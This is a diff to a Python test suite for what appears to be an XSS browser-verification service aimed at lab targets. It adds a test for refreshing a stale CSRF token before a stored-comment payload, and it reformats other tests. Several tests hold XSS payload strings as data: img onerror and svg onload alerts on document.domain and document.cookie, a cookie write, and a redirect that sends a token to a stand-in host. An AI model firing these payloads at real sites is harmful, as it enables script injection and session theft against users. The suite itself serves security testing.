@@ -290,9 +290,7 @@ def start_verification(client: TestClient, candidate_id: str = "cand-1") -> dict
 
 def wait_done(client: TestClient, verification_id: str) -> dict:
     for _ in range(100):
-        body = client.get(
-            f"/api/v1/xss/browser-verifications/{verification_id}"
-        ).json()
+        body = client.get(f"/api/v1/xss/browser-verifications/{verification_id}").json()
         if body["state"] in {"completed", "failed", "cancelled"}:
             return body
         time.sleep(0.02)
@@ -363,9 +361,7 @@ def test_stored_comment_form_confirms_lab_payload_before_qwen(monkeypatch):
     monkeypatch.setattr(
         "app.services.xss_browser_verification_service.httpx.post", post
     )
-    monkeypatch.setattr(
-        "app.services.xss_browser_verification_service.httpx.get", get
-    )
+    monkeypatch.setattr("app.services.xss_browser_verification_service.httpx.get", get)
     runner = FakeRunner(confirmed=True)
     generator = FakePayloadGenerator(payload())
     tx = transaction(
@@ -389,6 +385,51 @@ def test_stored_comment_form_confirms_lab_payload_before_qwen(monkeypatch):
     assert runner.calls[0]["attack_url"].endswith("/post?postId=3")
 
 
+def test_stale_comment_csrf_is_refreshed_before_the_lab_payload(monkeypatch):
+    def post(url, **kwargs):
+        csrf = (kwargs.get("data") or {}).get("csrf")
+        if csrf == "fresh":
+            return _HttpText(
+                '<a href="/post?postId=3">Back to the blog</a>',
+                url,
+            )
+        return _HttpText("Invalid CSRF token", url)
+
+    def get(url, **kwargs):
+        del kwargs
+        if "postId=3" in str(url):
+            return _HttpText("<section>zxq9<b>x</section>", url)
+        fresh = COMMENT_FORM.replace('value="tok"', 'value="fresh"')
+        return _HttpText(fresh, url)
+
+    monkeypatch.setattr(
+        "app.services.xss_browser_verification_service.httpx.post", post
+    )
+    monkeypatch.setattr("app.services.xss_browser_verification_service.httpx.get", get)
+    runner = FakeRunner(confirmed=True)
+    tx = transaction(
+        url="http://lab.example/post?postId=seed",
+        body=COMMENT_FORM,
+    )
+    run = active_run(
+        structural_status="dom_sink",
+        selected=candidate(name="postId"),
+    )
+    with client_for(
+        tx=tx,
+        run=run,
+        generator=FakePayloadGenerator(payload()),
+        runner=runner,
+    ) as client:
+        created = start_verification(client)
+        final = wait_done(client, created["verification_id"])
+
+    assert final["verdict"] == "confirmed_xss"
+    attempt = final["payload_attempts"][0]
+    assert attempt["payload_id"] == "lab_sheet_stored_html"
+    assert runner.calls[0]["attack_url"].endswith("/post?postId=3")
+
+
 def test_unmatched_comment_form_does_not_attack_encoded_post_id(monkeypatch):
     def post(url, **kwargs):
         del kwargs
@@ -404,9 +445,7 @@ def test_unmatched_comment_form_does_not_attack_encoded_post_id(monkeypatch):
     monkeypatch.setattr(
         "app.services.xss_browser_verification_service.httpx.post", post
     )
-    monkeypatch.setattr(
-        "app.services.xss_browser_verification_service.httpx.get", get
-    )
+    monkeypatch.setattr("app.services.xss_browser_verification_service.httpx.get", get)
     generator = FakePayloadGenerator(payload())
     tx = transaction(
         url="http://lab.example/post?postId=seed",
@@ -512,19 +551,13 @@ def test_browser_unavailable_returns_contract_verdict_without_generating_payload
 def test_policy_rejects_expected_signal_payload_mismatch():
     bad = payload("<p>__TOKEN__</p>")
 
-    assert (
-        validate_payload_candidate(bad, "q")
-        == "EXPECTED_SIGNAL_PAYLOAD_MISMATCH"
-    )
+    assert validate_payload_candidate(bad, "q") == "EXPECTED_SIGNAL_PAYLOAD_MISMATCH"
 
 
 def test_policy_rejects_text_only_javascript_words_without_execution_context():
     bad = payload("rrrrr console.log(__TOKEN__)")
 
-    assert (
-        validate_payload_candidate(bad, "q")
-        == "EXPECTED_SIGNAL_PAYLOAD_MISMATCH"
-    )
+    assert validate_payload_candidate(bad, "q") == "EXPECTED_SIGNAL_PAYLOAD_MISMATCH"
 
 
 def test_policy_allows_script_string_boundary_payloads():
@@ -534,9 +567,7 @@ def test_policy_allows_script_string_boundary_payloads():
 
 
 def test_static_payload_keywords_are_not_rejected_by_policy():
-    catalog_payload = payload(
-        "<img src=x onerror=alert(document.domain)>"
-    )
+    catalog_payload = payload("<img src=x onerror=alert(document.domain)>")
     navigation = payload(
         "<img src=x onerror=\"console.log('__TOKEN__');"
         "window.location='https://example.test/?t=__TOKEN__'\">"
@@ -558,9 +589,7 @@ def test_cookie_and_domain_markers_are_policy_allowed():
         "<svg onload=\"alert(document.cookie+'__TOKEN__')\">",
         expected_signal=BrowserSignalType.DIALOG_MARKER,
     )
-    domain_marker = payload(
-        "<img src=x onerror=alert(document.domain)>"
-    )
+    domain_marker = payload("<img src=x onerror=alert(document.domain)>")
     cookie_write = payload(
         "<svg onload=\"document.cookie='x=__TOKEN__';alert('__TOKEN__')\">",
         expected_signal=BrowserSignalType.DIALOG_MARKER,
